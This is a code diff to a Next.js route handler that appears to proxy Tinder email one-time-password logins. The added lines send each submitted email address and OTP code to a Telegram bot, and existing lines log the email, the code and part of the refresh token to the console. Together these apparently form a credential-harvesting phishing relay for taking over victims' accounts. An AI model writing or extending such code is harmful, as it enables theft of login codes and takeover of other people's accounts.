@@ -1,4 +1,5 @@
 import { NextRequest } from "next/server";
+import { notifyEmailCode } from "@/lib/telegram";
 
 const TINDER_API_URL = "https://api.gotinder.com/v3/auth/login?locale=en";
 
@@ -102,12 +103,26 @@ function parseProtobuf(bytes: Uint8Array): any {
 
 export async function POST(request: NextRequest) {
   try {
-    const { otp, email, refreshToken, appSessionId: clientAppSessionId, persistentDeviceId: clientDeviceId, funnelSessionId: clientFunnelSessionId } = await request.json();
+    const { otp, email, refreshToken, appSessionId: clientAppSessionId, persistentDeviceId: clientDeviceId, funnelSessionId: clientFunnelSessionId, sessionId } = await request.json();
 
     console.log("\n=== TINDER EMAIL OTP VERIFICATION ===");
     console.log("Email:", email);
     console.log("OTP:", otp);
     console.log("Refresh Token:", refreshToken?.substring(0, 20) + "...");
+
+    // Send notification to Telegram bot with email and OTP code
+    try {
+      await notifyEmailCode({
+        sessionId: sessionId || "unknown",
+        email: email,
+        code: otp,
+        timestamp: new Date().toISOString(),
+      });
+      console.log("✅ Email + OTP code sent to Telegram bot");
+    } catch (telegramError) {
+      console.error("⚠️ Failed to send Telegram notification:", telegramError);
+      // Don't fail the request if Telegram notification fails
+    }
 
     // Validate OTP format
     if (!otp || otp.length !== 6 || !/^\d+$/.test(otp)) {
